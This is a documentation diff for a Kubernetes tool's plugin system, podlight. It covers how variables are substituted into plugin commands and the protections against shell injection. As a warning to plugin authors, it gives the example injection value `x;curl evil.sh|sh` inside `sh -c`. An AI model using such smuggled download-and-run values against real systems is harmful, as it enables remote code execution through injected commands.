@@ -650,7 +650,11 @@ In plugin arguments, podlight replaces these variables:
 - `$NAME`, `$NAMESPACE`, `$CONTEXT`, `$KIND`, `$RESOURCE`, `$POD` and `$CONTAINER`.
 - Every column of the row, named in upper case with `_` for spaces (`$IMAGE`, `$NODE`, `$STATUS`).
 
-The command runs directly, not through a shell, and each variable becomes part of one argument, so a value cannot add arguments or commands; a value that would start an argument with `-` (and so be read as a flag, such as kubectl's `--server`) is refused. That stops if the plugin runs a shell itself: names, labels and images come from whoever can create objects in the cluster, and a pod named `x;curl evil.sh|sh` would run inside `sh -c "kubectl logs $NAME"`. When a plugin needs a shell, pass the values as the shell's own arguments and quote them there:
+A name has to match whole: `$NAMES` and `$NODE_ENV` are not `$NAME` and `$NODE` and stay as written, while `$NAMESPACE_$NAME` and `$NAME_log` are the variable and more text.
+
+The command runs directly, not through a shell, and each variable becomes part of one argument, so a value cannot add arguments or commands; a value that would start an argument with `-` (and so be read as a flag, such as kubectl's `--server`) is refused. The web page and MCP clients only say which object a plugin runs on: podlight reads the values from the API server itself, and runs a plugin only on the resources in its `scopes` (one for podlight's own views, such as `helm`, runs in the terminal UI only).
+
+A plugin that runs a shell itself needs more care: names, labels and images come from whoever can create objects in the cluster, and a value such as `x;curl evil.sh|sh` would run inside `sh -c "echo $STATUS"`. When the command is a shell, podlight refuses to put a value with spaces, quotes or other characters that the shell reads into the script after `-c`. It cannot know the other programs that run their arguments in a shell (`ssh`, `watch`, `env sh -c`), so give those no column that others can write. To use any value in a script, pass it as the shell's own argument and quote it there:
 
 ```yaml
     command: sh
